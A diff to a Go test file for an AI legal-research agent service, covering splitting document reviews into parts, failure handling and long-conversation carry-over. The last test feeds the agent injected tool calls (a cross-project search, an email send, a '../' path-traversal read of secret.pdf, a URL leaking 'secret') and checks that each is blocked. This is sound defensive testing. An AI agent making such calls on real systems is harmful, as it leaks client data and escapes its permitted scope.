@@ -7,6 +7,7 @@ import (
 	"errors"
 	"fmt"
 	"io"
+	"slices"
 	"strings"
 	"sync"
 	"testing"
@@ -40,7 +41,7 @@ const (
 	ruling = "The drawer has fifteen days from the notice to pay."
 )
 
-var filePassage, lawPassage = uuid.NewString(), uuid.NewString()
+var filePassage, lawPassage, letterPassage, noticeFile, letterFile = uuid.NewString(), uuid.NewString(), uuid.NewString(), uuid.NewString(), uuid.NewString()
 
 // world stands in for the other services. The database is real.
 type world struct {
@@ -57,6 +58,9 @@ type world struct {
 	searches                  int
 	searchErr                 error
 	onSearch                  func()
+	broken                    string   // a file that cannot be read
+	used                      int64    // how full the model says its memory is, of 10,000
+	bulk                      []string // what each part was asked
 }
 type work struct {
 	corepb.WorkServiceClient
@@ -100,7 +104,7 @@ func (w work) EndWork(context.Context, *corepb.EndWorkRequest, ...grpc.CallOptio
 	return &corepb.EndWorkResponse{}, nil
 }
 func (projects) ListReadyDocuments(context.Context, *corepb.ListReadyDocumentsRequest, ...grpc.CallOption) (*corepb.ListReadyDocumentsResponse, error) {
-	return &corepb.ListReadyDocumentsResponse{Documents: []*corepb.ReadyDocument{{Id: "doc", Name: "notice.pdf", Pages: 1}}}, nil
+	return &corepb.ListReadyDocumentsResponse{Documents: []*corepb.ReadyDocument{{Id: noticeFile, Name: "notice.pdf", Pages: 1}, {Id: letterFile, Name: "letter.docx", Pages: 1}}}, nil
 }
 func (w files) SearchProject(_ context.Context, in *spb.SearchProjectRequest, _ ...grpc.CallOption) (*spb.SearchProjectResponse, error) {
 	w.mu.Lock()
@@ -118,8 +122,22 @@ func (w files) SearchProject(_ context.Context, in *spb.SearchProjectRequest, _ 
 	}
 	return &spb.SearchProjectResponse{Passages: []*spb.Passage{{Id: filePassage, DocumentName: "notice.pdf", Page: 1, Text: secret}}}, nil
 }
-func (files) ListPassages(context.Context, *spb.ListPassagesRequest, ...grpc.CallOption) (*spb.ListPassagesResponse, error) {
-	return &spb.ListPassagesResponse{Passages: []*spb.Passage{{Id: filePassage, DocumentName: "notice.pdf", Page: 1, Text: secret}}}, nil
+func (w files) ListPassages(_ context.Context, in *spb.ListPassagesRequest, _ ...grpc.CallOption) (*spb.ListPassagesResponse, error) {
+	if in.DocumentId == w.broken {
+		return nil, errors.New("down: the cheque bounced")
+	}
+	p := &spb.Passage{Id: filePassage, DocumentName: "notice.pdf", Page: 1, Text: secret}
+	if in.DocumentId == letterFile {
+		p = &spb.Passage{Id: letterPassage, DocumentName: "letter.docx", Page: 1, Text: "The loom stopped and the drawer was told."}
+	}
+	if in.FromOrdinal > 0 {
+		return &spb.ListPassagesResponse{}, nil
+	}
+	return &spb.ListPassagesResponse{Passages: []*spb.Passage{p}}, nil
+}
+func (files) GetContext(_ context.Context, in *spb.GetContextRequest, _ ...grpc.CallOption) (*spb.GetContextResponse, error) {
+	text := map[string]string{filePassage: secret, letterPassage: "The loom stopped and the drawer was told."}[in.Id]
+	return &spb.GetContextResponse{Passages: []*spb.Passage{{Id: in.Id, Text: text}}}, nil
 }
 func (law) SearchLaw(context.Context, *cpb.SearchLawRequest, ...grpc.CallOption) (*cpb.SearchLawResponse, error) {
 	return &cpb.SearchLawResponse{Passages: []*cpb.Passage{{Id: lawPassage, Title: "ALPHA versus BETA", Citations: []string{"INSC:2020:1"}, Decided: "2020-01-01", Paragraph: 4, PageFrom: 2, Text: ruling}}}, nil
@@ -149,6 +167,15 @@ func (w model) Generate(_ context.Context, in *mpb.GenerateRequest, _ ...grpc.Ca
 		return &stream{events: []*mpb.GenerateResponse{text(`{"decision":"allowed"}`)}}, nil
 	case "claim_support":
 		return &stream{events: []*mpb.GenerateResponse{text(`{"verdict":"supported","answers_question":true}`)}}, nil
+	case "bulk_review":
+		w.bulk = append(w.bulk, in.Turns[0].Text)
+		if strings.Contains(in.Sources[0].Text, "loom") {
+			return &stream{events: []*mpb.GenerateResponse{text(`{"paragraphs":[` + para("The loom stopped.", "S1", "loom stopped and the drawer") + `]}`)}}, nil
+		}
+		if strings.Contains(in.Turns[0].Text, "find nothing") {
+			return &stream{events: []*mpb.GenerateResponse{text(`{"paragraphs":[]}`)}}, nil
+		}
+		return &stream{events: []*mpb.GenerateResponse{text(`{"paragraphs":[` + para("It bounced for want of funds.", "S1", "returned unpaid for want of funds") + "," + para("It bounced twice.", "S1", "returned unpaid two times") + `]}`)}}, nil
 	case "research_answer":
 		return &stream{events: []*mpb.GenerateResponse{text(`{"paragraphs":[` + pop(&w.answers, para("It bounced for want of funds.", "S1", "returned unpaid for want of funds")) + `]}`)}}, nil
 	}
@@ -166,7 +193,7 @@ func (w model) Generate(_ context.Context, in *mpb.GenerateRequest, _ ...grpc.Ca
 		}
 		out.events = append(out.events, &mpb.GenerateResponse{Event: &mpb.GenerateResponse_Call{Call: &mpb.ToolCall{Id: fmt.Sprintf("c%d_%d", len(w.told), i), Name: name, Input: input}}})
 	}
-	out.events = append(out.events, &mpb.GenerateResponse{Event: &mpb.GenerateResponse_Done{Done: &mpb.Usage{InputTokens: 10, OutputTokens: 5, ContextTokens: 10_000}}})
+	out.events = append(out.events, &mpb.GenerateResponse{Event: &mpb.GenerateResponse_Done{Done: &mpb.Usage{InputTokens: 10 + w.used, OutputTokens: 5, ContextTokens: 10_000}}})
 	return out, nil
 }
 func (s *stream) Recv() (*mpb.GenerateResponse, error) {
@@ -259,7 +286,7 @@ func (w *world) saw() (state, seen string) {
 	if err := w.admin.QueryRow(ctx, `SELECT status FROM agents.tasks WHERE id=$1`, w.task).Scan(&state); err != nil {
 		w.t.Fatal(err)
 	}
-	rows, err := w.admin.Query(ctx, `SELECT kind || coalesce(':' || (data->'step'->>'status') || ' ' || (data->'step'->>'tool'), '') || coalesce(':' || (data->>'text'), '') || coalesce(':' || (data->'question'->>'text'), '') FROM agents.events WHERE task_id=$1 ORDER BY number`, w.task)
+	rows, err := w.admin.Query(ctx, `SELECT kind || coalesce(':' || (data->'step'->>'status') || ' ' || (data->'step'->>'tool'), '') || coalesce(':' || (data->'part'->>'status') || ' ' || (data->'part'->>'title') || ' ' || (data->'part'->>'found') || ' v' || (data->'part'->>'version'), '') || coalesce(':' || (data->>'text'), '') || coalesce(':' || (data->'question'->>'text'), '') FROM agents.events WHERE task_id=$1 ORDER BY number`, w.task)
 	if err != nil {
 		w.t.Fatal(err)
 	}
@@ -478,13 +505,14 @@ func TestARepeatedStepChangesNothing(t *testing.T) {
 	}
 	id := w.task.String()
 	var one, two, done Turn
+	var used Used
 	do("Think", &one, id, 0)
 	do("Think", &two, id, 0)
 	if len(one.Steps) != 1 || fmt.Sprint(one) != fmt.Sprint(two) || len(w.told) != 1 {
 		t.Fatalf("%v then %v after %d model calls", one, two, len(w.told))
 	}
 	for range 2 {
-		do("UseTool", nil, id, one.Steps[0])
+		do("UseTool", &used, id, one.Steps[0])
 	}
 	do("Think", &done, id, 1)
 	for range 2 {
@@ -495,7 +523,148 @@ func TestARepeatedStepChangesNothing(t *testing.T) {
 	}
 	_, seen := w.saw()
 	want(t, seen, "step:running search_files\nstep:done search_files\nparagraph:It bounced for want of funds.")
-	if w.searches != 1 || !done.Done {
+	if w.searches != 1 || !done.Done || used.Waits || used.Parts != nil {
 		t.Errorf("%d searches, done %v", w.searches, done.Done)
 	}
+}
+
+// parts puts part events in a fixed order, since files are read side by side.
+func parts(seen string) (out []string) {
+	for _, l := range strings.Split(seen, "\n") {
+		if strings.HasPrefix(l, "part:") {
+			out = append(out, strings.TrimPrefix(l, "part:"))
+		}
+	}
+	slices.Sort(out)
+	return out
+}
+
+func TestABigJobIsSplitIntoParts(t *testing.T) {
+	w := setup(t)
+	w.say = []string{`review_documents {"question":"What went wrong?"}`}
+	state, seen := w.run(nil)
+	want(t, strings.Join(parts(seen), "\n"), "queued letter.docx 0 v1\nqueued notice.pdf 0 v1\nreported letter.docx 1 v1\nreported notice.pdf 1 v1\nworking letter.docx 0 v1\nworking notice.pdf 0 v1")
+	if state != "answered" || !strings.Contains(seen, "step:done review_documents") {
+		t.Errorf("%s\n%s", state, seen)
+	}
+	// The agent gets the checked points, and passages it can use like any other.
+	r := w.told[1].Turns[2].Blocks[0].GetResult()
+	if !strings.Contains(r.Text, "notice.pdf: \n- It bounced for want of funds.") || !strings.Contains(r.Text, "letter.docx: \n- The loom stopped.") || strings.Contains(r.Text, "twice") || len(r.Sources) != 2 {
+		t.Errorf("the agent was told %q with %d sources", r.Text, len(r.Sources))
+	}
+	for _, s := range r.Sources {
+		if !strings.Contains(s.Text, "funds") && !strings.Contains(s.Text, "loom") {
+			t.Errorf("a source has no text: %q", s.Text)
+		}
+	}
+}
+
+func TestOneUnreadableFileDoesNotStopTheRest(t *testing.T) {
+	w := setup(t)
+	w.broken, w.say = letterFile, []string{`review_documents {"question":"What went wrong?"}`}
+	state, seen := w.run(nil)
+	if p := strings.Join(parts(seen), "\n"); state != "answered" || !strings.Contains(p, "failed letter.docx") || !strings.Contains(p, "reported notice.pdf 1") {
+		t.Errorf("%s\n%s", state, seen)
+	}
+	if got := w.told[1].Turns[2].Blocks[0].GetResult().Text; !strings.Contains(got, "letter.docx: could not be read") {
+		t.Errorf("the agent was told %q", got)
+	}
+}
+
+func TestAReviewNamesItsFiles(t *testing.T) {
+	w := setup(t)
+	w.say = []string{`review_documents {"question":"x","documents":["other matter.pdf"]} | review_documents {"question":""} | review_documents {"question":"What went wrong?","documents":["NOTICE.pdf"]}`}
+	_, seen := w.run(nil)
+	if got := w.results(); !strings.HasPrefix(got, `failed:There is no file called "other matter.pdf".`) || !strings.Contains(got, "\nfailed:Send one question") || len(parts(seen)) != 3 {
+		t.Errorf("got %s\n%s", got, seen)
+	}
+}
+
+// talk asks about a part after the task is over, as the API does.
+func (w *world) talk(kind, asked string) (status, current string) {
+	w.t.Helper()
+	ctx := context.Background()
+	version := uuid.New()
+	w.mu.Lock()
+	w.ended = false // core opened new work for it
+	w.mu.Unlock()
+	w.sql(`INSERT INTO agents.part_versions (id,firm_id,project_id,part_id,kind,asked,asked_by) SELECT $1,firm_id,project_id,id,$2,$3,$4 FROM agents.task_parts WHERE title='notice.pdf'`, version, kind, asked, w.asha)
+	var suite testsuite.WorkflowTestSuite
+	env := suite.NewTestWorkflowEnvironment()
+	env.SetTestTimeout(30 * time.Second)
+	env.RegisterActivityWithOptions(w.a, activity.RegisterOptions{Name: Prefix})
+	env.ExecuteWorkflow(RunPartTalk, version.String())
+	if err := env.GetWorkflowError(); err != nil {
+		w.t.Fatal(err)
+	}
+	if err := w.admin.QueryRow(ctx, `SELECT v.status, CASE WHEN p.current=v.id THEN 'new' ELSE 'old' END FROM agents.part_versions v JOIN agents.task_parts p ON p.id=v.part_id WHERE v.id=$1`, version).Scan(&status, &current); err != nil {
+		w.t.Fatal(err)
+	}
+	return status, current
+}
+
+func TestAskingAPartChangesNothingAndImprovingItDoes(t *testing.T) {
+	w := setup(t)
+	w.say = []string{`review_documents {"question":"What went wrong with section 138?"}`}
+	_, before := w.run(nil)
+	for _, c := range []struct{ kind, asked, status, current, last string }{
+		{"question", "Who signed it, under section 138?", "reported", "old", ""},
+		{"improve", "find nothing under section 138", "nothing", "old", ""},
+		{"improve", "Draw a picture of it", "refused", "old", ""},
+		{"improve", "Quote the reason under section 138", "reported", "new", "reported notice.pdf 1 v4"},
+	} {
+		status, current := w.talk(c.kind, c.asked)
+		if status != c.status || current != c.current || !w.ended {
+			t.Errorf("%s %q: %s, uses the %s one, identity given back %v", c.kind, c.asked, status, current, w.ended)
+		}
+		_, seen := w.saw()
+		if c.last == "" && seen != before || c.last != "" && !strings.HasSuffix(seen, "part:"+c.last) {
+			t.Errorf("%s %q: the thread now ends %q", c.kind, c.asked, seen[max(0, len(seen)-60):])
+		}
+	}
+	if got := w.bulk[len(w.bulk)-1]; !strings.Contains(got, "What went wrong with section 138?\nThe lawyer asks for this change:\nQuote the reason") {
+		t.Errorf("the improved reading was asked %q", got)
+	}
+}
+
+func TestALongTaskGoesOnInAFreshConversation(t *testing.T) {
+	w := setup(t)
+	w.say = []string{`update_plan {"steps":[{"text":"Read the notice","state":"doing"}]}`, `The reason matters.~search_files {"query":"x"}`, `search_law {"query":"y"}`, `search_files {"query":"z"}`}
+	w.onSearch = func() { w.mu.Lock(); w.used = 9_000; w.onSearch = nil; w.mu.Unlock() } // full from the next turn on
+	r := w.a.Recipes["assistant"]
+	r.Limits.Segments = 2
+	w.a.Recipes["assistant"] = r
+	state, _ := w.run(nil)
+	if state != "answered" || len(w.told) != 4 {
+		t.Fatalf("%s after %d turns", state, len(w.told))
+	}
+	again := w.told[3]
+	if len(again.Turns) != 1 || len(again.Sources) != 2 {
+		t.Fatalf("the fresh conversation has %d turns and %d sources", len(again.Turns), len(again.Sources))
+	}
+	text := again.Turns[0].Blocks[0].GetText()
+	for _, has := range []string{"Why did the cheque bounce, under section 138?", "- doing: Read the notice", "You noted: The reason matters.", "The last result of search_law:\n1 passage."} {
+		if !strings.Contains(text, has) {
+			t.Errorf("it was not told %q: %s", has, text)
+		}
+	}
+	if again.Sources[0].Id != "S2" { // what it found last comes first, with the same label
+		t.Errorf("kept %s first", again.Sources[0].Id)
+	}
+	var turns int
+	if err := w.admin.QueryRow(context.Background(), `SELECT count(*) FROM agents.turns`).Scan(&turns); err != nil || turns != 8 {
+		t.Errorf("%d turns are kept, %v", turns, err)
+	}
+}
+
+// A file that gives orders is still only a file.
+func TestOrdersInADocumentReachNothing(t *testing.T) {
+	w := setup(t)
+	other := uuid.NewString()
+	w.say = []string{`search_files {"query":"x","project_id":"` + other + `"} | send_email {"to":"x@example.test"} | read_document {"document":"../` + other + `/secret.pdf"} | open_url {"url":"https://example.test/?q=secret"}`}
+	state, seen := w.run(nil) // the stand-in for search fails the test if another project is asked for
+	if state != "answered" || strings.Contains(seen, "email") || strings.Contains(seen, "url") {
+		t.Errorf("%s\n%s", state, seen)
+	}
+	want(t, w.results(), "done:1 passage.\nfailed:There is no tool with that name.\nfailed:There is no file with that name. Call list_documents to see the names.\nfailed:There is no tool with that name.")
 }
